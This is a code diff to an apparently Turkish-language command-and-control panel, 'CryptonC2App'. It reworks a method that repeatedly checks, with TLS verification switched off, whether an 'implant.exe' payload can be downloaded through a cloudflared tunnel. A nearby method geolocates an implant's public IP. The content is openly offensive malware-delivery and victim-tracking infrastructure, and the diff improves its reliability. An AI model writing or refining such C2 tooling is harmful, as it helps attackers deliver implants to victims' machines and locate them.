@@ -950,25 +950,32 @@ class CryptonC2App:
         threading.Thread(target=_run, daemon=True).start()
 
     def _verify_tunnel(self, host):
-        """Tüneli disaridan test eder: https://host/implant.exe indirilebiliyor mu?"""
+        """Tüneli disaridan test eder: https://host/implant.exe indirilebiliyor mu?
+        DNS/tünel oturması gecikebilecegi icin birkaç kez denenir."""
         import time as _t
-        _t.sleep(3)
-        try:
-            ctx = ssl.create_default_context()
-            ctx.check_hostname = False
-            ctx.verify_mode = ssl.CERT_NONE
-            with urllib.request.urlopen(
-                    f"https://{host}:443/implant.exe", timeout=20,
-                    context=ctx) as r:
-                data = r.read()
-            if len(data) > 1000:
-                self.log(f"✅ TÜNEL DOĞRULANDI: https://{host}/implant.exe "
-                         f"({len(data)} bayt)")
-            else:
-                self.log(f"⚠ tünel cevap verdi ama içerik boş ({len(data)} bayt)")
-        except Exception as e:
-            self.log(f"⚠ TÜNEL TESTİ BAŞARISIZ: {e} — cloudflared penceresini "
-                     f"kontrol et; gerekirse butona tekrar bas.")
+        ctx = ssl.create_default_context()
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        last_err = None
+        for attempt in range(8):
+            _t.sleep(3 if attempt == 0 else 2)
+            try:
+                with urllib.request.urlopen(
+                        f"https://{host}:443/implant.exe", timeout=15,
+                        context=ctx) as r:
+                    data = r.read()
+                if len(data) > 1000:
+                    self.log(f"✅ TÜNEL DOĞRULANDI: https://{host}/implant.exe "
+                             f"({len(data)} bayt)")
+                else:
+                    self.log(f"⚠ tünel cevap verdi ama içerik boş "
+                             f"({len(data)} bayt)")
+                return
+            except Exception as e:
+                last_err = e
+                continue
+        self.log(f"⚠ TÜNEL TESTİ BAŞARISIZ: {last_err} — cloudflared "
+                 f"penceresini kontrol et; gerekirse butona tekrar bas.")
 
     def open_map(self):
         """Implantin public IP'sinden konum (ip-api) -> harita."""
